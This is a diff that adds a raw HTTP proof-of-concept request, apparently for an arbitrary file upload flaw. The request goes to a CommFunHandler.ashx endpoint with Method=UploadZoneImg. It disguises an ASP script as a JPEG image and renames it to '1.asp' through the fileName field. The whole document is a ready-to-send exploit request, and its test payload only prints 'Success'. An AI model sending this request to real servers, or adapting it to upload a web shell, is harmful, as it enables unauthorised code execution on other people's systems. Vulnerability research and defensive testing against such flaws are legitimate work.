@@ -1,0 +1,42 @@
+POST /SystemManager/Comm/CommFunHandler.ashx HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate
+Accept-Language: en
+Connection: keep-alive
+Content-Length: 896
+Content-Type: multipart/form-data; boundary=--------------------------354575237365372692397370
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.93 Safari/537.36
+
+
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="file"; filename="1.txt"
+Content-Type: image/jpeg
+
+<%
+Response.Write("Success")
+%>
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="fileName"
+
+1.asp
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="Method"
+
+UploadZoneImg
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="solutionNo"
+
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="siteNo"
+
+1
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="showNo"
+
+1
+----------------------------354575237365372692397370
+Content-Disposition: form-data; name="showingNo"
+
+1
+----------------------------354575237365372692397370--
